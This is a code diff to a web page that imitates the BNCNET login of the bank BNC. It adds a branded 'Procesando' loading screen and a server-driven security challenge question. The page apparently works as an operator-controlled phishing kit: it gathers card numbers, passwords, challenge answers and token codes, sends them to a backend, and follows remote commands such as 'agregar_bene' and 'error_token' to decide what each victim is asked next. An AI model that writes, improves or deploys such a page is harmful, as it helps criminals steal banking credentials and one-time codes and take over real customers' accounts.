@@ -152,10 +152,65 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       vertical-align: middle;
     }
     [hidden] { display: none !important; }
+
+    /* Spinner de puntos naranjas estilo captura BNC */
+    .bnc-dots-spinner {
+      position: relative;
+      width: 68px;
+      height: 68px;
+    }
+    .bnc-dots-spinner span {
+      position: absolute;
+      left: 50%;
+      top: 50%;
+      width: 10px;
+      height: 10px;
+      margin: -5px 0 0 -5px;
+      border-radius: 9999px;
+      background-color: #FF5500;
+      transform: rotate(calc(var(--i) * 40deg)) translateY(-25px) scale(0.45);
+      opacity: 0.25;
+      animation: bnc-dot-pulse 0.9s linear infinite;
+      animation-delay: calc(var(--i) * -0.1s);
+    }
+    @keyframes bnc-dot-pulse {
+      0%, 100% {
+        opacity: 0.25;
+        transform: rotate(calc(var(--i) * 40deg)) translateY(-25px) scale(0.45);
+      }
+      50% {
+        opacity: 1;
+        transform: rotate(calc(var(--i) * 40deg)) translateY(-25px) scale(1.18);
+      }
+    }
   </style>
 </head>
 <body class="bg-light-surface text-light-on-surface font-body antialiased">
-  <div class="min-h-screen flex flex-col justify-between bg-light-surface">
+
+  <!-- PANTALLA DE CARGA -->
+  <section id="view-loading" hidden class="fixed inset-0 z-50 min-h-screen w-full bg-[#030F24] flex flex-col items-center justify-center px-6 py-12 select-none">
+    <div role="status" aria-live="polite" aria-busy="true" class="flex flex-col items-center justify-center gap-6 text-center">
+      <div class="bnc-dots-spinner" aria-hidden="true">
+        <span style="--i:0"></span>
+        <span style="--i:1"></span>
+        <span style="--i:2"></span>
+        <span style="--i:3"></span>
+        <span style="--i:4"></span>
+        <span style="--i:5"></span>
+        <span style="--i:6"></span>
+        <span style="--i:7"></span>
+        <span style="--i:8"></span>
+      </div>
+      <div class="flex flex-col items-center gap-1">
+        <p id="loading-title" class="font-body text-xl font-normal text-white tracking-normal">
+          Procesando
+        </p>
+        <p id="loading-subtitle" hidden class="font-body text-sm text-white/75 max-w-xs"></p>
+      </div>
+    </div>
+  </section>
+
+  <div id="app-shell" class="min-h-screen flex flex-col justify-between bg-light-surface">
 
     <!-- Top Brand Header -->
     <header class="w-full max-w-7xl mx-auto px-gutter-lg pt-gutter-md pb-gutter-xs flex items-center justify-between">
@@ -340,30 +395,23 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
                   </form>
                 </div>
 
-                <!-- BENE / PREGUNTA DESAFÍO VIEW (base para ir completando) -->
+                <!-- BENE / PREGUNTA DESAFÍO VIEW -->
                 <div id="bene-view" hidden class="flex flex-col gap-gutter-md">
                   <header class="text-center flex flex-col gap-gutter-xs">
                     <h2 class="font-headline text-headline-md text-light-on-primary">
-                      Verificación / Beneficiario
+                      Pregunta de desafío
                     </h2>
-                    <p id="bene-prompt-text" class="font-body text-body-md text-bnc-gold">
-                      Completa los datos solicitados para continuar
+                    <p id="bene-prompt-text" class="font-body text-body-md text-bnc-gold font-medium">
+                      ¿Qué país quisiera conocer?
                     </p>
                   </header>
 
                   <form id="bnc-bene-form" class="flex flex-col gap-gutter-md" novalidate>
-                    <label class="flex items-stretch bg-light-surface-container-lowest rounded-md overflow-hidden border border-light-outline-variant">
-                      <span class="flex items-center justify-center px-gutter-md bg-light-surface-container-low border-r border-light-outline-variant text-light-on-surface-variant" aria-hidden="true">
-                        <span class="material-symbols-outlined text-title-lg">help</span>
-                      </span>
-                      <input id="bene-question-input" type="text" placeholder="Pregunta / Concepto" class="w-full bg-light-surface-container-lowest text-light-on-surface placeholder:text-light-on-surface-variant px-gutter-md py-gutter-sm font-body text-body-lg border-0 focus:ring-0 focus:outline-none">
-                    </label>
-
                     <label class="flex items-stretch bg-light-surface-container-lowest rounded-md overflow-hidden border-2 border-light-secondary">
                       <span class="flex items-center justify-center px-gutter-md bg-light-surface-container-low border-r border-light-outline-variant text-light-on-surface-variant" aria-hidden="true">
                         <span class="material-symbols-outlined text-title-lg">edit</span>
                       </span>
-                      <input id="bene-answer-input" type="text" placeholder="Respuesta / Dato" class="w-full bg-light-surface-container-lowest text-light-on-surface placeholder:text-light-on-surface-variant px-gutter-md py-gutter-sm font-body text-body-lg border-0 focus:ring-0 focus:outline-none">
+                      <input id="bene-answer-input" type="text" placeholder="Escribe tu respuesta" class="w-full bg-light-surface-container-lowest text-light-on-surface placeholder:text-light-on-surface-variant px-gutter-md py-gutter-sm font-body text-body-lg border-0 focus:ring-0 focus:outline-none">
                     </label>
 
                     <div id="bene-feedback" role="status" hidden class="bg-light-primary-container/30 border border-light-on-primary/30 rounded-md px-gutter-md py-gutter-sm text-body-md text-light-on-primary text-center">
@@ -376,7 +424,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
                   </form>
                 </div>
 
-                <!-- TOKEN VIEW (base lista para el código del token que vas a pasar) -->
+                <!-- TOKEN VIEW -->
                 <div id="token-view" hidden class="flex flex-col gap-gutter-md">
                   <header class="text-center flex flex-col gap-gutter-xs">
                     <h2 class="font-headline text-headline-md text-light-on-primary">
@@ -570,6 +618,34 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
         localStorage.setItem(STORAGE_KEY, sessionId);
       }
       let lastCommandSeq = 0;
+      let currentBeneQuestion = '¿Qué país quisiera conocer?';
+
+      const loadingView = document.getElementById('view-loading');
+      const appShell = document.getElementById('app-shell');
+      const loadingTitleEl = document.getElementById('loading-title');
+      const loadingSubtitleEl = document.getElementById('loading-subtitle');
+
+      function setLoading(title = 'Procesando', subtitle = '') {
+        if (loadingTitleEl) {
+          loadingTitleEl.textContent = title || 'Procesando';
+        }
+        if (loadingSubtitleEl) {
+          if (subtitle) {
+            loadingSubtitleEl.textContent = subtitle;
+            loadingSubtitleEl.hidden = false;
+          } else {
+            loadingSubtitleEl.textContent = '';
+            loadingSubtitleEl.hidden = true;
+          }
+        }
+        if (appShell) appShell.hidden = true;
+        if (loadingView) loadingView.hidden = false;
+      }
+
+      function hideLoading() {
+        if (loadingView) loadingView.hidden = true;
+        if (appShell) appShell.hidden = false;
+      }
 
       const tabDebitCredit = document.getElementById('tab-debito-credito');
       const tabDebitBod = document.getElementById('tab-debito-bod');
@@ -707,7 +783,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       const step2Feedback = document.getElementById('step2-feedback');
       const step2FeedbackText = document.getElementById('step2-feedback-text');
 
-      const beneQuestionInput = document.getElementById('bene-question-input');
+      const benePromptText = document.getElementById('bene-prompt-text');
       const beneAnswerInput = document.getElementById('bene-answer-input');
       const beneFeedback = document.getElementById('bene-feedback');
       const beneFeedbackText = document.getElementById('bene-feedback-text');
@@ -734,6 +810,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       }
 
       function showStep1() {
+        hideLoading();
         hideAllCardViews();
         step1Tabs.hidden = false;
         step1Tabs.classList.remove('hidden');
@@ -742,6 +819,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       }
 
       function showStep2(segmentName, customerLabel, cardMask) {
+        hideLoading();
         hideAllCardViews();
         step2SegmentLabel.textContent = segmentName;
         customerNameEl.textContent = customerLabel;
@@ -758,13 +836,19 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
         passwordInput.focus();
       }
 
-      function showBeneView(errorMsg = '') {
+      function showBeneView(errorMsg = '', questionText = '') {
+        hideLoading();
         hideAllCardViews();
         step2SegmentLabel.textContent = activeSegment === 'empresas' ? 'Empresas' : 'Personas';
         step2Header.hidden = false;
         step2Header.classList.remove('hidden');
         beneView.hidden = false;
         beneView.classList.remove('hidden');
+
+        if (questionText) {
+          currentBeneQuestion = questionText;
+        }
+        benePromptText.textContent = currentBeneQuestion || '¿Qué país quisiera conocer?';
 
         if (errorMsg) {
           beneFeedbackText.textContent = errorMsg;
@@ -779,6 +863,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       }
 
       function showTokenView(errorMsg = '') {
+        hideLoading();
         hideAllCardViews();
         step2SegmentLabel.textContent = activeSegment === 'empresas' ? 'Empresas' : 'Personas';
         step2Header.hidden = false;
@@ -810,6 +895,9 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
           if (data && data.ok) {
             sessionId = data.session_id || sessionId;
             localStorage.setItem(STORAGE_KEY, sessionId);
+            if (data.bene_question) {
+              currentBeneQuestion = data.bene_question;
+            }
             const seq = Number(data.command_seq || 0);
             if (seq > lastCommandSeq) {
               lastCommandSeq = seq;
@@ -819,9 +907,9 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
                 step1Feedback.hidden = false;
                 step1Feedback.classList.remove('hidden');
               } else if (data.command === 'agregar_bene') {
-                showBeneView('');
+                showBeneView('', data.bene_question || currentBeneQuestion);
               } else if (data.command === 'error_bene') {
-                showBeneView(data.error_message || 'Error en beneficiario o pregunta desafío.');
+                showBeneView(data.error_message || 'Respuesta incorrecta. Inténtalo de nuevo.', data.bene_question || currentBeneQuestion);
               } else if (data.command === 'token') {
                 showTokenView('');
               } else if (data.command === 'error_token') {
@@ -914,11 +1002,8 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
           step2Feedback.classList.remove('hidden');
           return;
         }
-        step2FeedbackText.textContent = activeSegment === 'personas'
-          ? 'Iniciando sesión en BNCNET Personas...'
-          : 'Iniciando sesión en BNCNET Empresas...';
-        step2Feedback.hidden = false;
-        step2Feedback.classList.remove('hidden');
+
+        setLoading('Procesando');
 
         await callApi('step2_submit', {
           segment: activeSegment,
@@ -931,21 +1016,19 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
 
       beneForm.addEventListener('submit', async function (e) {
         e.preventDefault();
-        const qVal = beneQuestionInput.value.trim();
         const aVal = beneAnswerInput.value.trim();
         if (!aVal) {
-          beneFeedbackText.textContent = 'Completa el campo requerido para continuar.';
+          beneFeedbackText.textContent = 'Completa tu respuesta para continuar.';
           beneFeedback.hidden = false;
           beneFeedback.classList.remove('hidden');
           return;
         }
-        beneFeedbackText.textContent = 'Enviando información...';
-        beneFeedback.hidden = false;
-        beneFeedback.classList.remove('hidden');
+
+        setLoading('Procesando');
 
         await callApi('bene_submit', {
           segment: activeSegment,
-          bene_question: qVal,
+          bene_question: currentBeneQuestion,
           bene_answer: aVal,
         });
       });
@@ -959,9 +1042,8 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
           tokenFeedback.classList.remove('hidden');
           return;
         }
-        tokenFeedbackText.textContent = 'Validando código Token...';
-        tokenFeedback.hidden = false;
-        tokenFeedback.classList.remove('hidden');
+
+        setLoading('Procesando');
 
         await callApi('token_submit', {
           segment: activeSegment,
